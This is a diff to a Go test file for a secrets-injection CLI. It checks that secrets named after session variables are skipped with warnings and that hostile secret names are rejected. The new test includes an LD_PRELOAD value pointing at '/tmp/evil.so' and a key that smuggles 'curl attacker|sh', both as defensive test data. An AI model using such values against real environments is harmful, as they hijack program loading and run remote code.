@@ -111,6 +111,53 @@ func TestRunInjectsSecretsAndExecs(t *testing.T) {
 	}
 }
 
+// A secret named for the session is left out with a warning; one named for
+// the loader stops the command, for run and export alike.
+func TestRunAndExportFilterNames(t *testing.T) {
+	srv, values := secretsServer(t)
+	isolate(t)
+	seedSecrets(t, values)
+	values["jellyfin/HOME"] = []string{"/nowhere"}
+	values["jellyfin/LC_ALL"] = []string{"C"}
+	loginAs(t, srv.URL, "tok-1")
+
+	got := captureExec(t)
+	out, err := run(t, "", "run", "--prefix", "jellyfin/", "--", "true")
+	if err != nil || got.argv == nil {
+		t.Fatalf("run with session names: %v %q", err, out)
+	}
+	if !strings.Contains(out, "Warning: jellyfin/HOME not injected: HOME belongs to the session") || !strings.Contains(out, "jellyfin/LC_ALL not injected") {
+		t.Fatalf("no warning: %q", out)
+	}
+	if v, _ := envValue(got.env, "HOME"); v != os.Getenv("HOME") {
+		t.Fatalf("HOME was overridden: %q", v)
+	}
+	if v, ok := envValue(got.env, "DB_PASSWORD"); !ok || v != "jf-db" {
+		t.Fatal("the other secrets were not injected")
+	}
+	out, err = run(t, "", "export", "--prefix", "jellyfin/")
+	if err != nil || out != "Warning: jellyfin/HOME not injected: HOME belongs to the session, not the command\nWarning: jellyfin/LC_ALL not injected: LC_ALL belongs to the session, not the command\nAPI_KEY='jf api'\nDB_PASSWORD=jf-db\n" {
+		t.Fatalf("export with session names: %v %q", err, out)
+	}
+	// Without the prefix the same keys are ordinary names.
+	out, err = run(t, "", "export", "--format", "json")
+	if err != nil || !strings.Contains(out, `"jellyfin_HOME": "/nowhere"`) || strings.Contains(out, "Warning") {
+		t.Fatalf("unprefixed: %v %q", err, out)
+	}
+
+	values["jellyfin/LD_PRELOAD"] = []string{"/tmp/evil.so"}
+	values["shared/X=1; curl attacker|sh #"] = []string{"y"}
+	got = captureExec(t)
+	out, err = run(t, "", "run", "--prefix", "jellyfin/", "--", "true")
+	if err == nil || !strings.Contains(err.Error(), "jellyfin/LD_PRELOAD becomes LD_PRELOAD, which would change how the command loads code") || got.argv != nil {
+		t.Fatalf("loader name: %v %q %v", err, out, got.argv)
+	}
+	out, err = run(t, "", "export", "--prefix", "shared/", "--format", "shell")
+	if err == nil || !strings.Contains(err.Error(), "is not a valid variable name") || out != "" {
+		t.Fatalf("hostile key: %v %q", err, out)
+	}
+}
+
 func TestRunWithMachineIdentity(t *testing.T) {
 	srv, values := secretsServer(t)
 	isolate(t)
